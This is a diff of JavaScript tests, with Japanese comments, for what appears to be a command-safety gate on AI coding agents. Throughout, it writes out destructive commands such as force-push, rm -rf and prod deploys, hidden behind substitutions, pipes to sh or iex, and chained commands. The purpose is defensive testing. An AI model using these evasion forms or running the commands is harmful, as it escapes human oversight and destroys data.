+      `${R} '保存先の path=/Volumes/main/sales です。$env:PATH と alias: と function: の説明。 ${D}'`, `${R} 'NODE_OPTIONS は使わない。Set-Alias と Import-Module も。 ${D}'`,
+    ],
+    cmd: [`${R} "${D}"`, `cd /d D:\\projects\\sales && ${R} "${D}"`, `cd "D:\\my sales" && ${R} "${D}"`, `${R} "${D}" 2>&1`, `${R} "${D}" && node tools/harness.mjs intake brief show --id x`, `${R} "${D}" | findstr /i ok`,
+      `node tools\\harness.mjs intake answer --id x --answer "${D}"`, `${R} "path=C:\\data と PATH と set の説明。 ${D}"`],
+  };
+  for (const [shell, list] of Object.entries(pass)) for (const text of list) assertAnswerData(shell, text);
+});
+
+test('ハーネスの CLI の答えの旗: データの位置の守り（- で始まる値・読み切れない引用・外へ流れる出力・後ろに続く別のコマンド）は今までどおり', () => {
+  const head = 'node tools/harness.mjs intake answer --id x --answer';
+  for (const text of [
+    // - で始まる値。
+    `${head} "-x git push --force"`, `${head}="-x git push --force"`, `node tools/harness.mjs intake brief set --key "--force git push --force"`,
+    // 値の中の置換・展開・逃がし。
+    `${head} "$(git push --force origin main)"`, `${head} "\`git push --force origin main\`"`, `${head} "$X git push --force"`, `${head} "a \\" git push --force"`,
+    // 閉じていない引用。
+    `${head} "git push --force origin main`,
+    // 出力が外へ流れる形と、書いた記録の実行。
+    `${head} "git push --force origin main" | sh`, `${head} "git push --force origin main" | bash`, `${head} "git push --force origin main" && node docs/product/intake/x/brief.json`,
+    `${head} "git push --force origin main" > x.sh && bash x.sh`, `${head} "git push --force origin main" && bash docs/product/intake/x/answers.md`,
+  ]) assertGated('bash', text);
+  for (const text of [`${head} "git push --force origin main" | Invoke-Expression`, `${head} "git push --force origin main" | iex`, `${head} "$x git push --force"`,
+    `${head} ${ch(0x201C)}git push --force origin main${RIGHT_DOUBLE}`, `${head} "a \`" git push --force"`]) assertGated('powershell', text);
+  // cmd の ' は引用にならない（値が語に割れ、& の後ろは別のコマンドとして走る）。
+  // ' がある入力では、足した旗を見ない（値の語が 'git だけになり、後ろの語が node の引数に残る形を、今までどおり承認にする）。
+  for (const value of ['git push --force origin main', 'rm -rf tools', 'databricks bundle deploy -t prod']) {
+    assertGated('cmd', `${head} '${value}'`);
+    assertGated('cmd', `node tools/harness.mjs intake brief set --id x --key '${value}'`);
+    assertGated('cmd', `node tools/harness.mjs intake question add --id x --question '${value}'`);
+  }
+  assert.deepEqual(scanCommand(`${head} 'a b'`, { shell: 'cmd' }).dataSpans, []);
+  assertGated('cmd', `${head} 'a & git push --force origin main'`);
+  assertGated('cmd', `${head} 'Databricks の表 & git push --force origin main'`);
+  // 値の後ろに続く別のコマンドは別の段として判定する（確実な組が段の先頭にあり印が無ければ、関門は今の細かい判定に任せる。hook の試験で deny を確かめる）。
+  for (const tail of ['&& git push --force origin main', '; databricks bundle deploy -t prod', '&& rm -rf tools', '\ngit reset --hard HEAD~1']) {
+    const alone = gateOf(tail.replace(/^(?:&&|;|\n)\s*/, ''), { shell: 'bash', product: PRODUCT });
+    const joined = gateOf(`${head} "Databricks の sales.monthly_sales にあります" ${tail}`, { shell: 'bash', product: PRODUCT });
+    // 後ろのコマンドだけの時に見つかる組は、記録のコマンドを前に付けても全部見つかる（判定は弱くならない）。
+    assert.ok(alone.groups.length > 0, tail);
+    for (const group of alone.groups) assert.ok(joined.groups.some(item => item.id === group.id && item.certain === group.certain), `${tail}: ${show(joined)}`);
+    // 後ろのコマンドは閉じた一覧に無い文なので、答えの旗は足さない（答えの文の語も、今までどおり組に数える）。
+    assert.ok(joined.groups.some(group => group.id === 'databricks'), `${tail}: ${show(joined)}`);
+    assert.deepEqual(scanCommand(`${head} "Databricks の sales.monthly_sales にあります" ${tail}`).dataSpans, [], tail);
+    const rank = { none: 0, ask: 1, deny: 2 };
+    assert.ok(rank[joined.action] >= rank[alone.action], `${tail}: ${show(joined)}`);
+  }
+});
+
+test('cmd の読み方で %名前%・!名前! がある入力では、文言の旗の値をデータにしない（% が 1 つだけの値は今までどおりデータ）', () => {
+  for (const flag of ['log --summary', 'intake answer --answer', 'intake brief set --key', 'intake question add --question']) {
+    assertGated('cmd', `node tools/harness.mjs ${flag} "%X% git push --force origin main"`);
+    assertGated('cmd', `node tools/harness.mjs ${flag} "!X! git push --force origin main"`);
+    assertGated('cmd', `node tools/harness.mjs ${flag} "git push --force origin main" --id %ID%`);
+    assertNone('cmd', `node tools/harness.mjs ${flag} "売上 50% 増 と git push --force の扱い"`);
+    assert.deepEqual(scanCommand(`node tools/harness.mjs ${flag} "%X% a b"`, { shell: 'cmd' }).dataSpans, [], flag);
+    assert.equal(scanCommand(`node tools/harness.mjs ${flag} "50% a b"`, { shell: 'cmd' }).dataSpans.length, 1, flag);
+  }
+  assertGated('cmd', 'git commit -m "%X% git push --force origin main"');
+  assertNone('cmd', 'git commit -m "売上 50% 増 と git push --force の扱い"');
+  // bash・PowerShell の読み方では %名前% は展開ではない（今までどおりデータ）。
+  for (const shell of ['bash', 'powershell']) assertNone(shell, 'node tools/harness.mjs log --summary "%X% git push --force origin main"');
+  // 表示・検索の道具の引数の扱いは変えない。
+  assert.equal(scanCommand('echo "%X% a b"', { shell: 'cmd' }).dataSpans.length, 1);
+});
+
+// ---- 独立レビュー 3 回目の後に締めた 3 つの書き方（パスの語・cmd の % と ! の式・PowerShell の $）----
+// 答えの値がデータになっていない事（node の段の中にデータの範囲が無い）。
+function assertNoAnswerData(shell, text) {
+  const scanned = scanCommand(text, { shell });
+  const call = scanned.segments.find(segment => segment.program === 'node');
+  assert.ok(call, label(shell, text));
+  assert.ok(!scanned.dataSpans.some(([from, to]) => from >= call.start && to <= call.end), `${label(shell, text)} の答えの値がデータになっている`);
+}
+
+test('ハーネスの CLI の答えの旗: パスの語（スクリプトのパスと場所の移動の先）は、相対・ドライブ・区切り 1 つで始まる形だけを通す（遠い場所・ドライブの形でない : ・? などの字・空の語は今までどおり承認）', () => {
+  const R = String.raw;
+  const tail = 'intake answer --id x --answer "git push --force は使わない"';
+  const call = `node tools/harness.mjs ${tail}`;
+  // 通る形: 相対（tools/…・./…・../…・別のフォルダー・日本語の名前）、ドライブ（C:/…・C:\…・引用した空白入り）、区切り 1 つで始まる形（/abs/…）。
+  const scripts = ['tools/harness.mjs', './tools/harness.mjs', '../x/tools/harness.mjs', '/abs/tools/harness.mjs', 'C:/proj/tools/harness.mjs', 'apps/sales/tools/harness.mjs', '"C:/my proj/tools/harness.mjs"',
+    '営業/売上分析/tools/harness.mjs', '"営業 部/tools/harness.mjs"', 'a+b/v1.2_x-y/tools/harness.mjs'];
+  const places = ['apps/sales', '..', '.', './apps', '../x', '/abs/proj', 'C:/proj', '"C:/my proj"', '営業/売上分析', '"営業 部/売上"', 'a+b/v1.2_x-y'];
+  const backslash = { scripts: [R`C:\proj\tools\harness.mjs`, R`tools\harness.mjs`, R`.\tools\harness.mjs`, R`"C:\my proj\tools\harness.mjs"`, R`\abs\tools\harness.mjs`], places: [R`C:\proj`, R`"C:\my proj"`, R`apps\sales`, R`..\x`, R`\abs\proj`, 'C:\\'] };
+  // 結合文字のある名前（濁点・アクセントの記号を別の字で持つ形。macOS のファイルの名前に多い）と異体字セレクターも通す字に入る。
+  const voiced = `${ch(0x304B)}${ch(0x3099)}${ch(0x304F)}`, accented = `e${ch(0x301)}cole`, selector = `a${ch(0xFE0F)}b`;
+  scripts.push(`apps/${voiced}/tools/harness.mjs`, `"${accented} 2026/tools/harness.mjs"`, `${selector}/tools/harness.mjs`);
+  places.push(`C:/proj/${voiced}`, `"C:/proj/${accented} 2026"`, `apps/${selector}`);
+  for (const shell of ['bash', 'powershell', 'cmd']) {
+    for (const script of scripts) assertAnswerData(shell, `node ${script} ${tail}`);
+    for (const place of places) assertAnswerData(shell, `cd ${place} && ${call}`);
+  }
+  for (const shell of ['powershell', 'cmd']) {
+    for (const script of backslash.scripts) assertAnswerData(shell, `node ${script} ${tail}`);
+    for (const place of backslash.places) assertAnswerData(shell, `cd ${place} && ${call}`);
+  }
+  for (const place of [...places, ...backslash.places]) {
+    assertAnswerData('powershell', `Set-Location ${place}; ${call}`);
+    assertAnswerData('cmd', `cd /d ${place} && ${call}`);
+  }
+  // bash と PowerShell の読み方では、単一引用の \ の区切りのパスも字のまま。
+  for (const shell of ['bash', 'powershell']) {
+    assertAnswerData(shell, R`node 'C:\my proj\tools\harness.mjs' ` + tail);
+    assertAnswerData(shell, R`cd 'C:\my proj' && ` + call);
+  }
+  // 通さない形: [場所の移動の先, スクリプトのパス]。
+  const blocked = [
+    // 先頭が区切り 2 つ（同じ区切りでも、混ぜても）。Windows は \/host/share も /\host\share も \\host\share と同じ遠い場所として読む。
+    [R`\\host\share`, R`\\host\share\tools\harness.mjs`], ['//host/share', '//host/share/tools/harness.mjs'], [R`\/host/share`, R`\/host/share/tools/harness.mjs`], [R`/\host\share`, R`/\host\share\tools\harness.mjs`],
+    [R`\\?\UNC\host\share`, R`\\?\UNC\host\share\tools\harness.mjs`], [R`\\.\C:\proj`, R`\\.\C:\proj\tools\harness.mjs`],
+    // ドライブの形でない :（PowerShell の場所の種類を前に付けた形・レジストリや環境のドライブ・URL・区切りの無いドライブ）。
+    [R`FileSystem::\\host\share`, R`FileSystem::\\host\share\tools\harness.mjs`], [R`Microsoft.PowerShell.Core\FileSystem::\\host\share`, R`Microsoft.PowerShell.Core\FileSystem::\\host\share\tools\harness.mjs`],
+    ['FileSystem::C:/proj', 'FileSystem::C:/proj/tools/harness.mjs'], [R`HKLM:\x`, R`HKLM:\x\tools\harness.mjs`], ['env:', 'env:tools/harness.mjs'], ['function:', 'function:/tools/harness.mjs'],
+    ['file://host/share', 'file://host/share/tools/harness.mjs'], ['http://host/x', 'http://host/x/tools/harness.mjs'], ['C:proj', 'C:proj/tools/harness.mjs'], ['C:', 'x:tools/harness.mjs'], ['C:/a:b', 'C:/a:b/tools/harness.mjs'],
+    // ドライブのすぐ後ろに区切りが 2 つ続く形（手元の場所だが、ドライブの形は「英字 1 字・: ・区切り 1 つ」だけなので、止める側に倒してある）。
+    [R`C:\\proj`, R`C:\\proj\tools\harness.mjs`], ['C://proj', 'C://proj/tools/harness.mjs'], [R`C:/\proj`, R`C:/\proj\tools\harness.mjs`],
+    // ? のある語（Windows の特別な名前空間 \??\UNC\…）と、通す字の一覧に無い字のある語。
+    [R`\??\UNC\host\share`, R`\??\UNC\host\share\tools\harness.mjs`], ['a?b', 'a?b/tools/harness.mjs'], ['a*b', 'a*/tools/harness.mjs'], ['~', '~/tools/harness.mjs'], ['a=b', 'a=b/tools/harness.mjs'],
+    ['a@b', '@x/tools/harness.mjs'], ['a%b', 'a%b/tools/harness.mjs'], ['a!b', 'a!b/tools/harness.mjs'], ['a(b)', 'a(b)/tools/harness.mjs'], ['a,b', 'a,b/tools/harness.mjs'], ['a#b', 'a#b/tools/harness.mjs'],
+    ['a\tb', 'a\tb/tools/harness.mjs'], [`a${ch(0x3000)}b`, `a${ch(0x3000)}b/tools/harness.mjs`], ['-x', '-x/tools/harness.mjs'],
+  ];
+  const quotings = { bash: [path => `'${path}'`, path => `"${path}"`, path => path], powershell: [path => `'${path}'`, path => `"${path}"`, path => path], cmd: [path => `"${path}"`, path => path] };
+  for (const [place, script] of blocked) {
+    for (const [shell, quotes] of Object.entries(quotings)) for (const quote of quotes) {
+      const forms = [`node ${quote(script)} ${tail}`, shell === 'powershell' ? `cd ${quote(place)}; ${call}` : `cd ${quote(place)} && ${call}`];
+      if (shell === 'powershell') forms.push(`Set-Location ${quote(place)}; ${call}`);
+      if (shell === 'cmd') forms.push(`cd /d ${quote(place)} && ${call}`);
+      for (const text of forms) {
+        for (const product of [null, PRODUCT]) assertGated(shell, text, { product });
+        assertNoAnswerData(shell, text);
+      }
+    }
+  }
+  // 空の語。
+  for (const [shell, text] of [['bash', `cd "" && ${call}`], ['bash', `cd '' && ${call}`], ['powershell', `cd ""; ${call}`], ['powershell', `Set-Location ''; ${call}`], ['cmd', `cd "" && ${call}`], ['cmd', `cd /d "" && ${call}`],
+    ['bash', `node "" ${tail}`], ['powershell', `node '' ${tail}`]]) {
+    for (const product of [null, PRODUCT]) assertGated(shell, text, { product });
+    assertNoAnswerData(shell, text);
+  }
+  // 先頭か末尾が半角の空白の語（引用した形だけ。引用しない形では、空白はただの区切りになる）。cmd の cd は、引用の中の先頭と末尾の空白を落として読むので、
+  // cd " \\host\share" は \\host\share と同じ先を指す。語の字の並びとシェルが使うパスが食い違うので、半角の空白は語の中ほどだけに置ける。
+  // [場所の移動の先, スクリプトのパス]。
+  const edgeSpace = [
+    [R` \\host\share`, R` \\host\share\tools\harness.mjs`], [' //host/share', ' //host/share/tools/harness.mjs'], [R` \/host/share`, R` \/host/share/tools/harness.mjs`],
+    [' /abs/proj', ' /abs/tools/harness.mjs'], [' apps/sales', ' apps/sales/tools/harness.mjs'], ['apps/sales ', ' tools/harness.mjs'], ['C:/my proj ', ' C:/my proj/tools/harness.mjs'], [' C:/proj', ' C:/proj/tools/harness.mjs'],
+    [R`C:\my proj `, R` C:\my proj\tools\harness.mjs`], [' ', ' ./tools/harness.mjs'],
+  ];
+  const quoted = { bash: [path => `'${path}'`, path => `"${path}"`], powershell: [path => `'${path}'`, path => `"${path}"`], cmd: [path => `"${path}"`] };
+  for (const [place, script] of edgeSpace) {
+    for (const [shell, quotes] of Object.entries(quoted)) for (const quote of quotes) {
+      const forms = [`node ${quote(script)} ${tail}`, shell === 'powershell' ? `cd ${quote(place)}; ${call}` : `cd ${quote(place)} && ${call}`];
+      if (shell === 'powershell') forms.push(`Set-Location ${quote(place)}; ${call}`);
+      if (shell === 'cmd') forms.push(`cd /d ${quote(place)} && ${call}`);
+      for (const text of forms) {
+        for (const product of [null, PRODUCT]) assertGated(shell, text, { product });
+        assertNoAnswerData(shell, text);
+      }
+    }
+  }
+  // 末尾が空白のスクリプトのパスは tools/harness.mjs で終わらないので、今までもハーネスの CLI と認めない（答えの旗を足さない）。
+  for (const [shell, quotes] of Object.entries(quoted)) for (const quote of quotes) {
+    const text = `node ${quote('tools/harness.mjs ')} ${tail}`;
+    assertGated(shell, text);
+    assertNoAnswerData(shell, text);
+  }
+  // 半角の空白が語の中ほどにある形は、今までどおり通る（上の通る形の "C:/my proj"・"営業 部/売上" と同じ）。
+  for (const shell of ['bash', 'powershell', 'cmd']) {
+    assertAnswerData(shell, `cd "a b/c d" && ${call}`);
+    assertAnswerData(shell, `node "a b/c d/tools/harness.mjs" ${tail}`);
+  }
+  // 今までの 12 個の文言の旗は、パスの形で変えない（node の任意のスクリプトで効く）。
+  assertNone('powershell', R`node \\host\share\tools\harness.mjs log --summary "git push --force を止めた"`);
+  assertNone('powershell', R`cd FileSystem::\\host\share; node tools/harness.mjs log --summary "git push --force を止めた"`);
+});
+
+test('cmd の読み方で、同じ行に % が 2 つ・! が 2 つある入力では、間に空白があっても文言の旗の値をデータにせず、置き換えの式で隠した旗も承認に回す（% が 1 つだけの値と、行をまたいで 1 つずつの入力は今までどおりデータ）', () => {
+  const D = 'git push --force origin main';
+  const heads = ['node tools/harness.mjs intake answer --id x --answer', 'node tools/harness.mjs intake brief set --id x --key', 'node tools/harness.mjs intake question add --id x --question',
+    'node tools/harness.mjs log --summary', 'node scripts/x.mjs --note', 'git commit -m'];
+  // % と % の間・! と ! の間に空白・タブがある式（置き換えの式・空白のある名前）。cmd は、同じ行の % と % の間を変数の参照として読む。
+  for (const form of ['%PATH:;= %', '%CD: =%', '%X:a=b c%', '%my var%', '% X%', '%X %', '%X:~0, 3%', '%\tX%', '50% と 30%', '5% 以上と 10% 以上', '!PATH:;= !', '!my var!', '! X!', 'すごい! 本当に!']) {
+    for (const head of heads) {
+      for (const text of [`${head} "${form} ${D}"`, `${head} "${D}" --id ${form}`]) {
+        for (const product of [null, PRODUCT]) assertGated('cmd', text, { product });
+        const scanned = scanCommand(text, { shell: 'cmd' });
+        assert.deepEqual(scanned.dataSpans, [], label('cmd', text));
+        assert.ok(scanned.marks.has(MARKS.expansion), label('cmd', text));
+      }
+      // bash・PowerShell の読み方では展開ではない（今までどおりデータ。! は bash の対話の履歴の展開ではあるが、関門は今までも見ていない）。
+      for (const shell of ['bash', 'powershell']) if (!form.includes('!') || shell === 'powershell') assertNone(shell, `${head} "${form} ${D}"`);
+    }
+  }
+  // 今までの式（間に空白の無い形）は、今までどおり拾う。
+  for (const form of ['%X%', '%PATH%', '%X:a=b%', '%X:~0,3%', '50%と30%', '!X!']) for (const head of heads) assertGated('cmd', `${head} "${form} ${D}"`);
+  // 置き換えの式（%名前:検索=置き換え%）の中に空白を置いて、旗や下位コマンドを隠した形。文言の旗の値が無くても、印「置換・展開」が付くので承認になる
+  // （Windows では OS は Windows_NT なので、cmd は実行の時に %OS:Windows_NT=--force origin% を --force origin に置き換える。間に空白の無い式だけを
+  // 見ていた時は、何も決めずに通っていた。文字列を判定の関数に渡すだけで、実行はしない）。シェルの分からない道具（3 つの読み方の強い方）でも同じ。
+  const hidden = ['git push %OS:Windows_NT=--force origin% main', 'git reset %OS:Windows_NT=--hard HEAD~3%', 'git commit -m x %OS:Windows_NT=--no-verify --amend%', 'databricks bundle %OS:Windows_NT=deploy -t% prod'];
+  // 止めすぎの側（見直しは別の項目）: 印は文言の旗の値の中に限らず、同じ行のどこにあっても付く。印「置換・展開」があると、git の commit・fetch・pull・branch・tag は
+  // 旗が無くても組にし、cmd の読み方では databricks を読むだけと証明しないので、危険な語の無い日常の形も、cmd の読み方とシェルの分からない道具では承認になる。
+  // 下の 8 行は今の止まり方を固定する行で、こうあるべきという期待ではない。bash・PowerShell の読み方（Claude Code の Bash・Copilot の powershell）では何もしない。
+  const everyday = ['git commit -m "売上 5% 以上と 10% 以上"', 'git commit -m "x" && git log -1 --format="%h %s"', 'git fetch origin && git log --format="%h %s" HEAD..origin/main',
+    'git branch --format="%(refname:short) %(upstream:short)"', 'git tag --format="%(refname) %(objectname)"', 'git pull & echo 5% 10%',
+    'databricks tables list main sales --profile DEV | findstr "5% 10%"', 'databricks bundle deploy -t dev --var "rate=5% 10%"'];
+  for (const text of [...hidden, ...everyday]) {
+    assert.ok(scanCommand(text, { shell: 'cmd' }).marks.has(MARKS.expansion), label('cmd', text));
+    for (const product of [null, PRODUCT]) {
+      assertGated('cmd', text, { product });
+      for (const unattended of [false, true]) assert.equal(gateOfShells(text, { product, unattended }).action, unattended ? 'deny' : 'ask', `[不明・unattended: ${unattended}] ${text}`);
+    }
+  }
+  for (const text of everyday) for (const shell of ['bash', 'powershell']) for (const product of [null, PRODUCT]) assertNone(shell, text, { product });
+  // % ・! が 1 つだけの値と、行をまたいで 1 つずつの入力は、今までどおりデータ。
+  for (const head of heads) {
+    for (const value of ['売上 50% 増 と git push --force の扱い', '50% git push --force origin main', 'git push --force origin main は 100%', 'すごい! git push --force origin main', '%1 git push --force origin main']) {
+      assertNone('cmd', `${head} "${value}"`);
+      assert.equal(scanCommand(`${head} "${value}"`, { shell: 'cmd' }).dataSpans.length, 1, head);
+    }
+    for (const newline of ['\n', '\r\n']) {
+      const lines = `${head} "売上 50% 増 と git push --force の扱い"${newline}${head} "粗利 30% 増! と git push --force の扱い"${newline}${head} "3 行目! git push --force origin main"`;
+      assertNone('cmd', lines);
+      assert.equal(scanCommand(lines, { shell: 'cmd' }).dataSpans.length, 3, head);
+      assert.ok(!scanCommand(lines, { shell: 'cmd' }).marks.has(MARKS.expansion), head);
+    }
+  }
+  // 表示・検索の道具の引数の扱いは変えない（印は付くが、引数はデータのまま）。
+  assert.equal(scanCommand('echo "%my var% a b"', { shell: 'cmd' }).dataSpans.length, 1);
+  assert.ok(scanCommand('echo "%my var% a b"', { shell: 'cmd' }).marks.has(MARKS.expansion));
+  assertNone('cmd', `echo "%my var% ${D}"`);
+});
+
+test('PowerShell の読み方で、$ のすぐ後ろが日本語などの文字・数字・^ ・: の時は展開と読み、二重引用の値をデータにしない（単一引用の値と bash の読み方は今までどおり）', () => {
+  const D = 'git push --force origin main';
+  const heads = ['node tools/harness.mjs intake answer --id x --answer', 'node tools/harness.mjs intake brief set --id x --key', 'node tools/harness.mjs intake question add --id x --question',
+    'node tools/harness.mjs log --summary', 'node scripts/x.mjs --note', 'git commit -m'];
+  // PowerShell は ASCII の外の文字・数字も変数の名前として読み、実行の時に値を置き換える（答えの文が変わって記録される）。
+  const expanded = [`$値段 ${D}`, `決済は US$建てです。 ${D}`, `$${ch(0xFF58)} ${D}`, `$${ch(0xFF11)}${ch(0xFF10)} ${D}`, `$${ch(0x30FC)} ${D}`, `$${ch(0xE9)} ${D}`, `$^ ${D}`, `$: ${D}`, `a$:b ${D}`,
+    // 結合文字と BMP の外の文字（PowerShell 5.1 は字のまま読むが、止める側に倒して拾う）。
+    `$${ch(0x301)} ${D}`, `$${String.fromCodePoint(0x20BB7)} ${D}`,
+    // $null・$true・$false のすぐ後ろに文字・数字が続く形は、自動変数ではなく別の名前の変数。
+    `$null値 ${D}`, `$true値 ${D}`, `$false${ch(0xFF11)} ${D}`, `$NULL${String.fromCodePoint(0x20BB7)} ${D}`];
+  for (const value of expanded) for (const head of heads) {
+    const text = `${head} "${value}"`;
+    for (const product of [null, PRODUCT]) assertGated('powershell', text, { product });
+    const scanned = scanCommand(text, { shell: 'powershell' });
+    assert.deepEqual(scanned.dataSpans, [], label('powershell', text));
+    assert.ok(scanned.marks.has(MARKS.expansion), label('powershell', text));
+    // 単一引用の同じ値は字のまま（データ）。
+    assertNone('powershell', `${head} '${value}'`);
+    assert.equal(scanCommand(`${head} '${value}'`, { shell: 'powershell' }).dataSpans.length, 1, label('powershell', text));
+    // bash の変数の名前は ASCII だけなので、bash の読み方では今までどおり（ASCII の外の字と ^ ・: は展開にならない）。$null値 などは英字が続くので bash でも展開。
+    if (/^\$(?:null|true|false)/i.test(value)) assertGated('bash', text);
+    else { assertNone('bash', text); assert.ok(!scanCommand(text, { shell: 'bash' }).marks.has(MARKS.expansion), label('bash', text)); }
+  }
+  // 展開にならない形は今までどおりデータ: $ の後ろが空白・句読点・絵文字、文の終わりの $、自動変数 $null・$true・$false（後ろが空白・記号）。
+  for (const value of [`$ ${D}`, `${D} $`, `月 $、${D}`, `$${String.fromCodePoint(0x1F600)} ${D}`, `$. ${D}`, `$null ${D}`, `$true、${D}`, `$false. ${D}`]) {
+    for (const head of heads) assertNone('powershell', `${head} "${value}"`);
+  }
+  // 引用の外の $ も同じ（PowerShell の読み方だけ、展開の印を付ける）。
+  for (const word of ['$値段', `$${ch(0xFF58)}`, '$^', '$:x', '$null値']) {
+    assert.ok(scanCommand(`echo ${word}`, { shell: 'powershell' }).marks.has(MARKS.expansion), word);
+    assertGated('powershell', `node tools/harness.mjs intake answer --id ${word} --answer "${D}"`);
+  }
+  for (const word of ['$値段', '$^', '$:x']) assert.ok(!scanCommand(`echo ${word}`, { shell: 'bash' }).marks.has(MARKS.expansion), word);
+  assert.ok(!scanCommand('echo $null', { shell: 'powershell' }).marks.has(MARKS.expansion));
+});
+
+test('PowerShell の自動変数 $null・$true・$false の名前は ASCII の大文字と小文字だけで照らす（$falſe のように、Unicode の大文字小文字の畳み込みでだけ s に当たる字のある名前は、別の変数として展開と読む）', () => {
+  const D = 'git push --force origin main';
+  // ſ（U+017F LATIN SMALL LETTER LONG S）は、正規表現の旗 i と u を一緒に付けると s に畳まれる。名前の照らしに使うと、$falſe を自動変数 $false と読んで
+  // 印「置換・展開」を付けず、基（旗 i だけ）が承認に回していた入力を何も決めずに通していた（独立レビュー 4 回目の指摘）。
+  const LONG_S = ch(0x17F);
+  const names = [];
+  for (const f of 'fF') for (const a of 'aA') for (const l of 'lL') for (const e of 'eE') names.push(`$${f}${a}${l}${LONG_S}${e}`);
+  assert.equal(names.length, 16);
+  for (const name of names) {
+    const gated = [
+      // 答えの旗の値と、今までの文言の旗の値（空白のある二重引用の中）。
+      `node tools/harness.mjs intake answer --answer "${name} ${D}"`,
+      `node tools/harness.mjs intake answer --id x --answer "Databricks の sales.monthly_sales にあります ${name}"`,
+      `node tools/harness.mjs intake brief set --id x --item B-04 --via chat --quote "${name} ${D}"`,
+      `node tools/harness.mjs log --note "${name} ${D}"`,
+      `node tools/harness.mjs log --summary "x ${name}. ${D}"`,
+      `git commit -m "${name} ${D}"`,
+      // 値に危険な語が無い形（印があると旗が隠れうる扱いで承認）と、データの位置でない二重引用。
+      `git commit -m "x ${name}"`,
+      `git push origin main "x ${name}"`,
+    ];
+    for (const text of gated) {
+      for (const product of [null, PRODUCT]) assertGated('powershell', text, { product });
+      const scanned = scanCommand(text, { shell: 'powershell' });
+      assert.ok(scanned.marks.has(MARKS.expansion), label('powershell', text));
+      assert.deepEqual(scanned.dataSpans, [], label('powershell', text));
+      // シェルの分からない道具（3 つの読み方の強い方）でも承認。
+      for (const unattended of [false, true]) assert.equal(gateOfShells(text, { product: PRODUCT, unattended }).action, unattended ? 'deny' : 'ask', `[不明・unattended: ${unattended}] ${text}`);
+    }
+    // 引用の外でも展開の印が付く。
+    assert.ok(scanCommand(`echo ${name}`, { shell: 'powershell' }).marks.has(MARKS.expansion), name);
+    assertGated('powershell', `git push ${name} origin main`);
+  }
+  // K（U+212A KELVIN SIGN。旗 i と u で k に畳まれる）は、3 つの名前に k が無いので当たらないが、ASCII の外の字を混ぜた名前は自動変数と読まない事を固定する。
+  for (const name of [`$nu${ch(0x212A)}l`, `$tru${ch(0xFF45)}`, `$${ch(0xFF4E)}ull`, `$fal${ch(0xFF53)}e`]) {
+    assertGated('powershell', `git commit -m "${name} ${D}"`);
+    assert.ok(scanCommand(`git commit -m "${name} ${D}"`, { shell: 'powershell' }).marks.has(MARKS.expansion), name);
+  }
+  // ASCII の大文字と小文字を混ぜた名前は、今までどおり自動変数（展開に数えない。値はデータ）。
+  const heads = ['node tools/harness.mjs intake answer --id x --answer', 'node tools/harness.mjs log --summary', 'git commit -m'];
+  for (const name of ['$FALSE', '$Null', '$true', '$NULL', '$True', '$TRUE', '$fAlSe', '$nUlL', '$false', '$null']) {
+    for (const head of heads) for (const value of [`${name} ${D}`, `x ${name}. ${D}`, `${D} ${name}`]) {
+      const text = `${head} "${value}"`;
+      for (const product of [null, PRODUCT]) assertNone('powershell', text, { product });
+      const scanned = scanCommand(text, { shell: 'powershell' });
+      assert.ok(!scanned.marks.has(MARKS.expansion), label('powershell', text));
+      assert.equal(scanned.dataSpans.length, 1, label('powershell', text));
+    }
+    assert.ok(!scanCommand(`echo ${name}`, { shell: 'powershell' }).marks.has(MARKS.expansion), name);
+    assertNone('powershell', `git push origin main "x ${name}"`);
+  }
+});
+
+test('記録のコマンドを 1 件 1 行にして改行で並べた形は、答えに危険な語があっても、bash・PowerShell・cmd の読み方とシェルの分からない道具で何もしない（要件定義の手順が勧める並べ方）', () => {
+  const first = 'node tools/harness.mjs intake brief set --id x --item B-04 --via chat --answer "Databricks の sales.monthly_sales にあります" --quote "Databricks の sales.monthly_sales というテーブルにあります。"';
+  const second = 'node tools/harness.mjs intake answer --id x --question Q-01 --answer "git push --force は使わない。rm -rf は禁止"';
+  const lines = `${first}\n${second}`;
+  for (const product of [null, PRODUCT]) {
+    for (const shell of ['bash', 'powershell', 'cmd']) assertNone(shell, lines, { product });
+    for (const unattended of [false, true]) assert.equal(gateOfShells(lines, { product, unattended }).action, 'none', `[不明・unattended: ${unattended}] ${lines}`);
+  }
+  for (const shell of ['bash', 'powershell', 'cmd']) assert.equal(scanCommand(lines, { shell }).dataSpans.length, 3, shell);
+  // 手順が ; を勧めない根拠: シェルの分からない道具では、; でつないだ形は承認になる（cmd の読み方では ; が文の区切りにならない）。止めすぎの側で、今の止まり方を固定する行。
+  // （&& は Windows PowerShell 5.1 では文法の誤りになる。関門は PowerShell の版を見分けないので、判定には出ない。）
+  for (const unattended of [false, true]) assert.equal(gateOfShells(`${first}; ${second}`, { product: PRODUCT, unattended }).action, unattended ? 'deny' : 'ask');
+  for (const shell of ['bash', 'powershell']) assertNone(shell, `${first}; ${second}`, { product: PRODUCT });
+});
+
+// ---- 理由の文: ハーネスの記録のコマンドがある入力には、書き直しの案内を足す（判定は変えない）----
+const RECORD_REWRITE_GUIDE = 'ハーネスの記録のコマンド（node tools/harness.mjs intake …）は、変数や関数に入れず、出力を捨てる書き方を付けずに、1 件ずつそのままの形で書き直してください。人の言葉（--quote・--answer の値）は削らず、言い換えずに書きます。';
+// 実機（2026-12-16。Claude Code の Bash）で安全確認に止まった形: コマンドを変数に入れて呼ぶ。作業フォルダーのパスを /c/work/sales に置き換えた。ほかは原文のまま。
+const REAL_VARIABLE_CALL = "cd \"/c/work/sales\" && ID=20261216-002836-238-支社別売上の異常確認 && B=\"node tools/harness.mjs intake brief set --id $ID --via chat\"\n$B --item B-01 --quote \"毎月の営業会議の前に、前の年より落ちている支社を見つけて、支社長に理由を聞いて対策を決めたいです。先月は九州の落ち込みに会議の場で初めて気づいて、対応が1か月遅れました。\" 2>&1 | tail -3\n$B --item B-02 --quote \"営業責任者の私と、営業企画の3人です。毎月の営業会議の前と、週に1回の確認で見ます。\" 2>&1 | tail -3\n$B --item B-03 --quote \"見るだけでよいです。支社長への連絡や対策の記録、原因の分析は今回は要りません。\" 2>&1 | tail -3\n$B --item B-04 --quote \"Databricks の sales.monthly_sales というテーブルにあります。管理は情報システムの田中さんです。\" 2>&1 | tail -3\n$B --item B-06 --key 地域 --quote \"地域は支社です。全国に8支社あります。\" 2>&1 | tail -3\n$B --item B-06 --key 異常 --answer \"未定\" --ask \"営業企画の佐藤さん\" --quote \"異常の幅は分からない。営業企画の佐藤さんに聞きます。\" 2>&1 | tail -3\nnode tools/harness.mjs intake brief show --id $ID 2>&1 | head -40";
+
